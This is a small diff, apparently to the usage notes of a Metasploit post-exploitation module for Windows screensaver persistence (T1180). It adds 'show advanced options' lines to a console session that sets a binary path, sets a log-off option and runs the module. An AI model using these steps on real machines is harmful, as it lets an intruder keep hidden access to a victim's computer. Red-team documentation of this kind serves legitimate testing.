@@ -63,9 +63,11 @@
       msf5 exploit(multi/handler) > search T1180
       msf5 exploit(multi/handler) > use post/windows/escalate/SCRNSAVE_T1180_persistence
       msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > info
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > show advanced options
       msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > set LOOT_FOLDER /root
       msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > set APPL_PATH C:\\Users\\pedro\\Desktop\\binary.exe
       msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > set LOG_OFF true
+      msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > show advanced options
       msf5 post(windows/escalate/SCRNSAVE_T1180_persistence) > exploit
   
   
